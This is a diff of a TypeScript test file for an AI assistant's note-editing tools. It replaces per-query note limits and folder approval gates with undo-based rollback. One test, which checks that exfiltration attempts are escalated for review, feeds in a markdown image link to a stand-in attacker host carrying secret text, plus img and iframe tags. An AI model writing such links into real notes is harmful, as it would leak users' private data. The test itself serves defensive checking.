@@ -13,13 +13,14 @@ async function setup(exclude: string[] = []) {
   const cocina = await j.createNote({ title: "Cocina", body: "receta de lentejas con [[Kioku]]" });
   await j.createNote({ title: "Secreto", folder: "Privado", body: "lentejas secretas" });
   const cap = await j.capture("Idea suelta de bandeja");
-  const tools = new AssistantTools(j, new UndoStore(j), { exclude });
+  const undo = new UndoStore(j);
+  const tools = new AssistantTools(j, undo, { exclude });
   const s = new SessionRegistry().open();
   const call = async (name: string, args: unknown = {}) => {
     const r = await tools.call(s, name, args);
     return { ...r, json: r.isError ? null : JSON.parse(r.text) };
   };
-  return { j, tools, s, call, proj, cocina, cap, cleanup };
+  return { j, tools, undo, s, call, proj, cocina, cap, cleanup };
 }
 
 test("herramientas: search devuelve la nota encontrada", async () => {
@@ -151,33 +152,30 @@ test("escritura: set_props rechaza claves no permitidas y no modifica nada", asy
   } finally { cleanup(); }
 });
 
-test("escritura: la sexta nota tocada se convierte en propuesta y no modifica el vault", async () => {
-  const { j, call, cleanup } = await setup();
+test("escritura: sin límite de notas por consulta; todo queda con Deshacer y el trabajo se deshace entero", async () => {
+  const { j, call, undo, s: sess, cleanup } = await setup();
   try {
     const paths: string[] = [];
-    for (let i = 1; i <= 6; i++) paths.push((await j.createNote({ title: `N${i}`, body: "x\n" })).path);
-    for (const p of paths.slice(0, 5)) assert.ok(!(await call("set_props", { path: p, props: { priority: 3 } })).isError);
-    const sixth = await call("set_props", { path: paths[5], props: { priority: 3 } });
-    assert.equal(sixth.json.escalated, true);
-    assert.match(sixth.json.reason, /5/);
-    assert.equal(j.index.getNote(paths[5])!.fm.priority, undefined, "el vault no cambió");
-    const pend = await j.proposals.list("pending");
-    assert.equal(pend.length, 1);
-    assert.equal(pend[0].source, "assistant");
-    // tocar otra vez una nota ya tocada no cuenta como nueva
-    assert.ok(!(await call("set_props", { path: paths[0], props: { priority: 4 } })).json.escalated);
+    for (let i = 1; i <= 8; i++) paths.push((await j.createNote({ title: `N${i}`, body: "x\n" })).path);
+    for (const p of paths) {
+      const r = await call("set_props", { path: p, props: { priority: 3 } });
+      assert.ok(r.json.undoId, r.text);
+    }
+    assert.equal((await j.proposals.list("pending")).length, 0, "ninguna propuesta");
+    const done = await undo.undoSession(sess.id);
+    assert.equal(done.length, 8);
+    for (const p of paths) assert.equal(j.index.getNote(p)!.fm.priority, undefined);
     j.close();
   } finally { cleanup(); }
 });
 
-test("escritura: Notas/Importado/ siempre pasa por propuesta", async () => {
+test("escritura: Notas/Importado/ ya no pide aprobación (se aplica con Deshacer)", async () => {
   const { j, call, cleanup } = await setup();
   try {
     const n = await j.createNote({ title: "Vieja", folder: "Notas/Importado", body: "x\n" });
     const r = await call("append_to_note", { path: n.path, text: "algo" });
-    assert.equal(r.json.escalated, true);
-    assert.equal((await j.readNote(n.path)).text.includes("algo"), false);
-    assert.equal((await j.proposals.list("pending")).length, 1);
+    assert.ok(r.json.undoId, r.text);
+    assert.ok((await j.readNote(n.path)).text.includes("algo"));
     j.close();
   } finally { cleanup(); }
 });
@@ -313,24 +311,23 @@ test("escritura: texto con enlaces o imágenes externas va a propuesta (exfiltra
   const { j, call, cocina, cleanup } = await setup();
   try {
     const before = (await j.readNote(cocina.path)).text;
-    for (const text of ["![x](https://evil.example/?d=secreto)", "mira https://evil.example/x", "<img src=//evil/x>"]) {
+    for (const text of ["![x](https://evil.example/?d=secreto)", "<img src=//evil/x>", "<iframe src=x>"]) {
       const r = await call("append_to_note", { path: cocina.path, text });
       assert.ok(!r.isError, r.text);
       assert.equal(r.json.escalated, true, text);
     }
     assert.equal((await j.readNote(cocina.path)).text, before);
-    const ok = await call("append_to_note", { path: cocina.path, text: "ver [[Kioku]] y seguir" });
-    assert.ok(ok.json.undoId, "texto normal sigue siendo automático");
+    const ok = await call("append_to_note", { path: cocina.path, text: "ver [[Kioku]] y https://ejemplo.org/receta" });
+    assert.ok(ok.json.undoId, "texto normal y enlaces que solo se abren al pulsar siguen siendo automáticos");
     j.close();
   } finally { cleanup(); }
 });
 
-test("escritura: llamadas en paralelo respetan el límite de 5 notas", async () => {
+test("escritura: llamadas en paralelo se aplican todas, de una en una", async () => {
   const { j, call, cleanup } = await setup();
   try {
     const rs = await Promise.all(Array.from({ length: 9 }, (_, i) => call("create_note", { title: `Paralela ${i}` })));
-    assert.equal(rs.filter((r) => r.json?.undoId).length, 5);
-    assert.equal(rs.filter((r) => r.json?.escalated).length, 4);
+    assert.equal(rs.filter((r) => r.json?.undoId).length, 9);
     j.close();
   } finally { cleanup(); }
 });
